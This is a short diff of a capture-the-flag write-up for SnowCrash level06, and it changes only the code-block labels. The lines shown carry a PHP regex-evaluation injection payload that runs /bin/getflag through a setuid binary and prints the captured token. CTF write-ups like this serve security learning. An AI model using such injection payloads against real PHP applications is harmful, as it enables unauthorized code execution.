@@ -1,6 +1,6 @@
 # Abstract
 
-```shell
+```console
 level06@SnowCrash:~$ echo '[x ${`/bin/getflag`}]' > /tmp/regex.txt
 level06@SnowCrash:~$ ./level06 /tmp/regex.txt
 PHP Notice:  Undefined variable: Check flag.Here is your token : wiok45aaoguiboiki2tuin6ub
@@ -15,7 +15,7 @@ PHP Notice:  Undefined variable: Check flag.Here is your token : wiok45aaoguiboi
 
 In the home directory we find two files when running `ls`: 
 
-```shell
+```console
 level06@SnowCrash:~$ ls -l
 total 12
 -rwsr-x---+ 1 flag06 level06 7503 Aug 30  2015 level06
